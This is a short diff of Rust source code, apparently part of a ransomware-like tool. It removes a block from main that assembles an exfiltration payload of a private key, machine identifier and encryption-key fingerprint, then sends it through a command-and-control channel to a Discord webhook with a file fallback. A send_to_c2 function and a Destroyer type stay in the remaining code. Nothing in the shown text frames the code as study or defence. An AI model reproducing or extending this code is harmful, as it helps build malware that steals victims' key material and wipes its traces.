@@ -68,8 +68,6 @@ impl Destroyer {
         Ok(())
     }
 
-
-
     fn send_to_c2(
         private_key: String,
         machine_identifier: String,
@@ -101,29 +99,6 @@ impl Destroyer {
 
 }
 fn main() -> Result<(), String> {
-
-    let mut payload = ExfilPayload {
-        private_key: pkg::random_hex(32),
-        machine_identifier: pkg::random_hex(16),
-        encryption_key_fingerprint: pkg::random_hex(20),
-    };
-
-    let mut c2 = C2::new();
-
-    // Use the single source of truth for the webhook URL.
-    let url = pkg::webhook_url();
-    if !url.is_empty() {
-        c2 = c2.with(Box::new(DiscordChannel { url }));
-    }
-
-    if let Some(path) = pkg::fallback_path() {
-        c2 = c2.fallback(Box::new(Fallback { path }));
-    }
-
-    let result = c2.send(&payload);
-
-    c2.destroy();
-    payload.destroy();
 
     std::thread::sleep(std::time::Duration::from_secs(5));
     Ok(())
